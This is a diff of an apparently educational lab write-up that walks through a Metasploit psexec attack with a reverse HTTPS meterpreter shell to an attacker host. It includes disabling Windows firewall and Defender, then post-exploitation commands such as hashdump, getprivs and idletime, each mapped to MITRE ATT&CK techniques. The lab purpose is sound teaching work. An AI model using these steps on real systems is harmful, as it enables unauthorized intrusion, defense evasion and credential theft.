@@ -217,22 +217,26 @@ REG ADD HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\system /v LocalA
 ```
 
 ## Set up PSExec in Metasploit
+* Before continuing, disable Windows firewall and defender if you have not already.
 On Kali:
 ```
+msfconsole -q
+
 use exploit/windows/smb/psexec
 set payload windows/x64/meterpreter/reverse_https
-set RHOST 10.0.17.56
+
+set RHOST <Window's IP>
 set SMBUSER champuser
-set SMBPASS [champuser's password]
+set SMBPASS <champuser's password>
 set LHOST 10.0.17.39
 set LPORT 8443
-show options
 exploit
 ```
 * **Note:** Port 8443 is a common HTTPS alternate port.
 * Once the session is established you can run the commands
 
 ## DEMO VIDEO: Enumeration
+
 
 ## Enumeration Commands
 
@@ -252,25 +256,25 @@ exploit
 * **Reveals:** All active TCP/UDP connections, listening ports, and connection states. Tells an attacker what services are running, what other systems this machine is communicating with, and potential lateral movement targets.
 * **MITRE ATT&CK ID:** T1049 - System Network Connections Discovery
 
-### net localgroup administrators 
-* **Reveals:** All members of the local Administrators group. Tells an attacker which accounts have admin privileges — high value targets for credential theft or lateral movement since these credentials likely work on other machines in the environment.
-* **MITRE ATT&CK ID:** T1069.001 - Permission Groups Discovery: Local Groups
+### getprivs
+* **Reveals:** Lists all Windows privileges currently enabled for the session such as `SeDebugPrivilege`, `SeImpersonatePrivilege`, and `SeTakeOwnershipPrivilege`. Tells an attacker exactly which privilege escalation techniques are available and whether token impersonation attacks are possible.
+* **MITRE ATT&CK ID:** T1134 — Access Token Manipulation
 
-### net user 
-* **Reveals:** Lists all local user accounts including disabled ones and built-in accounts like Administrator and Guest. Tells an attacker which accounts exist for potential password attacks, whether the built-in Administrator account is enabled, and identifies service accounts that may have elevated privileges worth targeting.
-* **MITRE ATT&CK ID:** T1087.001 - Account Discovery: Local Account
-
-### arp -a
+### arp
 * **Reveals:** The ARP cache reveals recently-communicated hosts including IP addresses and MAC addresses. Requiring no active scanning, it reads the local kernel's ARP table passively, generating zero network traffic. This makes it difficult to detect via network monitoring alone. The IP addresses exposed represent hosts this machine has recently communicated with and are therefore likely reachable lateral movement targets.
 * **MITRE ATT&CK ID:** T1016 - System Network Configuration Discovery
 
-### tasklist /v
-* **Reveals:** All running processes with verbose detail including username, memory usage, and window titles. Tells an attacker what security tools are running that need to be evaded, which processes run under SYSTEM or Administrator context for potential migration, and what applications and documents the user currently has open.
-* **MITRE ATT&CK ID:** T1057 - Process Discovery
+### hashdump
+* **Reveals:** Dumps all local user account password hashes from the SAM database including usernames and their NTLM hashes. Tells an attacker the credentials of every local account which can be cracked offline or used directly in pass-the-hash attacks against other machines on the network.
+* **MITRE ATT&CK ID:** T1003.002 — OS Credential Dumping: SAM
 
-### getuid
-* **Reveals:** The security context the Meterpreter session is running under — whether you're running as a standard user, Administrator, or SYSTEM. Critical for an attacker to know whether privilege escalation is needed before proceeding with post-exploitation.
-* **MITRE ATT&CK ID:** T1033 - System Owner/User Discovery
+### idletime
+* **Reveals:** Shows how long the current user has been idle on the system. Tells an attacker whether the user is actively at their computer right now — a long idle time means the attacker can operate more freely without risk of the user noticing suspicious activity like mouse movement or new windows appearing.
+* **MITRE ATT&CK ID:** T1033 — System Owner/User Discovery
+
+### route
+* **Reveals:** The full routing table including all network routes, interfaces and gateways. Reveals additional subnets the machine can reach that weren't visible in ipconfig, identifying potential pivot targets on isolated network segments.
+* **MITRE ATT&CK ID:** T1016 — System Network Configuration Discovery
 
 # Task 4: RDP as Initial Access 
 * **Objective:** Enable Remote Desktop Protocol on the target system and establish a graphical remote session using compromised credentials, demonstrating how attackers use RDP for hands-on-keyboard access and lateral movement.
